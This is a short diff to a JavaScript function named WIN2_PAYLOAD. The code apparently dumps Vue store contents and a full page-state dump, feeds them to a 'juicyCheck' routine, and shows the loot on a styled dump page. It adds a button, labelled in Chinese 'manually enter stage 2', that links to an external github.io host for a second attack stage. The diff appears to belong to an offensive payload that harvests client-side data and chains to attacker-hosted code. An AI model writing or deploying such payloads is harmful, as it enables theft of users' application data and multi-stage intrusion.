@@ -161,6 +161,7 @@ function WIN2_PAYLOAD() {
   }
   function writeDump() {
     try {
+      var z2 = 'https://ideet.github.io/huhu/deeptest/zero.html';
       var vs2 = dumpVueStores();
       juicyCheck('vuestores', JSON.stringify(vs2));
       var dump = fullDump();
@@ -170,7 +171,7 @@ function WIN2_PAYLOAD() {
         '<div style="background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap;min-height:100vh">' +
         '<div style="color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px">[H-016 P3-DUMP v4.15] ' + location.href + '</div>' +
         safe +
-        '<a href="' + ZERO + '?stage=2" style="display:block;margin:12px auto;padding:14px 40px;background:#c00;color:#fff;font-size:18px;border-radius:8px;width:60%;text-decoration:none;text-align:center">手动进入阶段2</a>' +
+        '<a href="' + z2 + '?stage=2" style="display:block;margin:12px auto;padding:14px 40px;background:#c00;color:#fff;font-size:18px;border-radius:8px;width:60%;text-decoration:none;text-align:center">手动进入阶段2</a>' +
         '</div>';
     } catch (e) { try { alert('dump err: ' + e); } catch (e9) { } }
   }
